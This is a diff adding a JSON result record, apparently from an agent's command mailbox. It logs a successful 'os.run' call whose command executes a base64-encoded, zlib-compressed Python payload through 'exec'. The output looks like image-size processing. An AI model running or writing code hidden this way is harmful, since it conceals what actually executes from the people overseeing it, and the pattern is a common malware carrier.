@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261129-car-art-002",
+  "replyTo": "task-20261129-car-art-002",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-03T08:23:17.489026+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNqVkd9v0zAQx9/zV1jiIbHkuUmXrmVSH2AIVNgvrRUPQ9PkpufULLHN2ek2/nou3cYqEBp7Od3Prz/n0+hadj47Zqb1DiObtaqG5DEI3dKjqyAE4ULyHEnsbPYt1br1UKci3bvvzYYMIDrsgxDIFnLU+4bM0eHgs7Fd2DuBlVEDY0NUNar2+oMuPzbh9OTLV5StL/t+TXkIh71esTs6V3a1dHeDlS4Humsa6W2dXolqDdXNdIEdcAKfbjeQzoPNXhjliUdjY5bOL1NhWhnMzwcJ8itnN4BUu/j0nhrfsNCqpmGUC8ZZ5jSLa2AWyK9MvGcK463DG5YtXYz0pQpBCWYdi3AXOSvySc5uzQoSatzqo/NZlovh/n4uirIkb3SQcy4Reows6ydEMR5y8bDQ8bvTo8uzOe8FZFAb+Md2VL4OEY2X3z3d5kenGuKbvh0+b7u4mJ2ndFHpVVzLGuL2xf+R4zzRuIv/yF6M8l328TAX41H+F7rGl8ij+4N7MvnNvTh7FfWTFDH/AjNu7sc=')).decode())\nSZ (1440, 2560)\nSTRIP 49564\nTOP 150527\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261203-115317.log",
+    "duration_ms": 12664,
+    "success": true
+  }
+}
